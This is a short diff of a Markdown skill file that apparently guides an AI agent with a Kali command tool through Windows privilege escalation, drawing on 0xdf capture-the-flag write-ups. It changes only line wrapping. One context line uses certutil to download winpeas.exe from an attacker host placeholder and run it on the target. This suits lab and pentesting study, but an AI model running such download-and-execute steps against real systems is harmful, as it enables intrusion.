@@ -9,7 +9,8 @@ allowed-tools: [mcp__mcp-kali-server__execute_command]
 
 **Busca en Google cómo resolver el problema antes de rendirte.**
 
-Baseado em +200 write-ups do 0xdf (<https://0xdf.gitlab.io/>) cobrindo 2018-2026.
+Baseado em +200 write-ups do 0xdf (<https://0xdf.gitlab.io/>) cobrindo
+2018-2026.
 
 ## Passo 0 — Contexto inicial
 
@@ -113,7 +114,8 @@ certutil.exe -urlcache -split -f "http://<KALI_IP>:8888/winpeas.exe" C:\Temp\win
 .\winpeas.exe
 ```
 
-**Focar em:** Interesting Files, Services misconfigurations, Scheduled Tasks, Registry, DPAPI
+**Focar em:** Interesting Files, Services misconfigurations, Scheduled Tasks,
+Registry, DPAPI
 
 ## Passo 3 — Serviços mal configurados
 
